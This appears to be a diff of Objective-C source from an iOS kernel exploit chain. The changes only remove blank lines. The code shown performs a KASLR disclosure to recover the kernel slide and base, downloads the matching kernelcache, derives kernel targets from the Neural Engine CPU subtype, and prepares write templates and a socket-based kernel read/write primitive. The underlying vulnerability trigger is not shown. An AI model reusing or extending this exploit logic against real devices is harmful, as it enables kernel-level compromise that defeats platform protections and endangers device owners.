@@ -167,7 +167,6 @@ static BOOL ValidSlideFields(const KRWTarget* target, uint64_t slide, uint64_t b
     if (!_exactWriteTemplate) return NO;
     _zeroTemplate = [self templateNamed:@(_target.zeroTemplate) length:_target.zeroTemplateSize sha:@(_target.zeroTemplateSHA256) error:error];
     if (!_zeroTemplate) return NO;
-
     NSString* layoutError = nil;
     KRWHWXSelectWriteLayouts(&_maximumWriteLayout, &_exactWriteLayout);
     _maximumWriteLayoutReady = YES;
@@ -192,11 +191,9 @@ static BOOL ValidSlideFields(const KRWTarget* target, uint64_t slide, uint64_t b
     if (!KRWReadANECPUSubtype(&hwxCPUSubtype, &subtypeError)) {
         return [self fail:subtypeError ?: @"could not read the ANE CPU subtype" code:11 error:error];
     }
-
     const unsigned timeoutSeconds = kKASLRDisclosureTimeoutSeconds;
     NSURL* cacheURL = [self kernelcacheCacheURLForMachine:machine build:build];
     BOOL preexistingCache = [NSFileManager.defaultManager fileExistsAtPath:cacheURL.path];
-
     KSLideStatus status = KSLideStatusError;
     KSLideResult result = {0};
     NSString* writableDirectory = self.documentsURL.path;
@@ -205,22 +202,18 @@ static BOOL ValidSlideFields(const KRWTarget* target, uint64_t slide, uint64_t b
             return [self fail:@"could not download the exact-build kernelcache" code:12 error:error];
         }
         [self emit:preexistingCache ? @"KASLR using cached exact-build kernelcache" : @"KASLR exact-build kernelcache ready"];
-
         [self emit:[NSString stringWithFormat:@"KASLR disclosure and target derivation starting "
                                                "(timeout=%u seconds)",
                                               timeoutSeconds]];
         status = kslide_resolve(cacheURL.path.fileSystemRepresentation, writableDirectory.fileSystemRepresentation, timeoutSeconds, &result);
         if (status != KSLideStatusKernelcacheUnavailable || !preexistingCache || attempt != 0) break;
-
         [self emit:@"KASLR cached kernelcache rejected; downloading a fresh copy"];
         [NSFileManager.defaultManager removeItemAtURL:cacheURL error:nil];
         preexistingCache = NO;
     }
-
     if (status != KSLideStatusPass) {
         return [self fail:[NSString stringWithFormat:@"KASLR disclosure did not pass: %s", kslide_last_reason()] code:12 error:error];
     }
-
     uint64_t slide = result.slide;
     uint64_t base = result.runtimeKernelBase;
     NSString* targetError = nil;
@@ -235,12 +228,10 @@ static BOOL ValidSlideFields(const KRWTarget* target, uint64_t slide, uint64_t b
     [self emit:@"KASLR resolved; preparing kernel access"];
     [self emit:[NSString stringWithFormat:@"KRW target derived: ANE subtype %u (%@/%@)", hwxCPUSubtype, machine, build]];
     if (![self loadTemplates:error]) return NO;
-
     uint64_t scratch = 0;
     if (__builtin_add_overflow(_target.scratchBase, slide, &scratch) || !KRWIsCanonicalKernelAddress(scratch) || _target.scratchSize < 0x3000) {
         return [self fail:@"scratch address overflow" code:14 error:error];
     }
-
     NSError* transportError = nil;
     if (![_transport startForTarget:&_target error:&transportError]) {
         return [self fail:transportError.localizedDescription code:16 error:error];
@@ -275,7 +266,6 @@ static BOOL ValidSlideFields(const KRWTarget* target, uint64_t slide, uint64_t b
     if (!self.ready) {
         return [self fail:@"primitive activation requires completed initialization" code:99 error:error];
     }
-
     NSError* carrierError = nil;
     if (![self openStableSocketCarrierWithError:&carrierError]) {
         if (error) *error = carrierError;
